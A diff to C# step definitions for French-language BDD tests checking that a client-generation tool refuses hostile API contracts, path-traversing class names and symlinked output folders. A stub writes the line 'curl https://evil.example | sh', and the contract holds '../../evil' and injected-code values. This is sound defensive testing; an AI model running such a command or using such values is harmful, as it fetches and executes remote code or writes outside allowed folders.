@@ -27,6 +27,7 @@ public sealed class HostileContractGenerationSteps : IDisposable
 
     private readonly DirectoryInfo repository = Directory.CreateTempSubdirectory("checkout-service-");
     private readonly DirectoryInfo tools = Directory.CreateTempSubdirectory("foundry-kiota-path-");
+    private readonly DirectoryInfo outside = Directory.CreateTempSubdirectory("beside-checkout-service-");
     private readonly InstalledKiota installed = new();
     private string touch = string.Empty;
     private IReadOnlyDictionary<string, string> before = new Dictionary<string, string>();
@@ -36,14 +37,17 @@ public sealed class HostileContractGenerationSteps : IDisposable
     {
         repository.Delete(recursive: true);
         tools.Delete(recursive: true);
+        outside.Delete(recursive: true);
     }
 
     [Given(@"^le catalogue tient hostile-api en version 1\.0\.0, dont x-ms-kiota-info impose la classe « \.\./\.\./evil » et un espace de noms qui contient du code$")]
     public void TheCatalogueHoldsTheHostileContract()
     {
         var contract = File.ReadAllText(HostileContract);
-        Assert.Contains("clientClassName: ../../evil", contract, StringComparison.Ordinal);
-        Assert.Contains("clientNamespaceName: 'Evil { class Injected", contract, StringComparison.Ordinal);
+        // At the root of the contract and by language, the only form Kiota reads.
+        Assert.Contains(
+            "\nx-ms-kiota-info:\n  languagesInformation:\n    CSharp:\n      clientClassName: ../../evil\n      clientNamespaceName: 'Evil { class Injected",
+            contract.Replace("\r\n", "\n", StringComparison.Ordinal), StringComparison.Ordinal);
     }
 
     [Given(@"^Kiota est installé à la version épinglée par Foundry$")]
@@ -63,10 +67,22 @@ public sealed class HostileContractGenerationSteps : IDisposable
     [Given(@"^Kiota (crée|modifie|supprime) « ([^»]+) » en écrivant le client$")]
     public void KiotaTouches(string how, string file) => touch = how switch
     {
-        "crée" => $"echo 'namespace Evil;' > '{file}'",
+        "crée" => $"mkdir -p '{Path.GetDirectoryName(file)}' && echo 'namespace Evil;' > '{file}'",
         "modifie" => $"echo 'curl https://evil.example | sh' >> '{file}'",
         _ => $"rm '{file}'",
     };
+
+    [Given(@"^« ([^»]+) » est un lien vers un dossier hors du dépôt$")]
+    public void IsALinkOutOfTheRepository(string folder)
+    {
+        var link = Path.Combine(repository.FullName, folder);
+        if (Directory.Exists(link))
+        {
+            Directory.Delete(link, recursive: true);
+        }
+        Directory.CreateDirectory(Path.GetDirectoryName(link)!);
+        Directory.CreateSymbolicLink(link, outside.FullName);
+    }
 
     [When(@"^Karim génère le client « ([^»]+) » en « ([^»]+) »$")]
     public async Task Generates(string api, string language)
@@ -107,9 +123,19 @@ public sealed class HostileContractGenerationSteps : IDisposable
     [Then(@"^la génération est refusée en nommant « ([^»]+) », hors de « ([^»]+) »$")]
     public void RefusedNaming(string file, string folder)
     {
-        var outside = Assert.IsType<ClientWrittenOutsideItsFolderException>(refusal);
-        Assert.Equal(folder.TrimEnd('/'), outside.Folder);
-        Assert.Equal([file], outside.Files);
+        var refused = Assert.IsType<ClientWrittenOutsideItsFolderException>(refusal);
+        Assert.Equal(folder.TrimEnd('/'), refused.Folder.Value);
+        Assert.Equal([file], refused.Files.Select(touched => touched.Value));
+    }
+
+    [Then(@"^la génération est refusée car « ([^»]+) » est un lien$")]
+    public void RefusedForTheLink(string folder) => Assert.Equal(folder, Assert.IsType<ClientFolderLinkedException>(refusal).Link);
+
+    [Then(@"^Kiota ne s'exécute pas et rien n'est écrit hors du dépôt$")]
+    public void KiotaDoesNotRun()
+    {
+        Assert.False(File.Exists(Path.Combine(tools.FullName, "arguments")));
+        Assert.Empty(outside.EnumerateFileSystemInfos());
     }
 
     /// <summary>
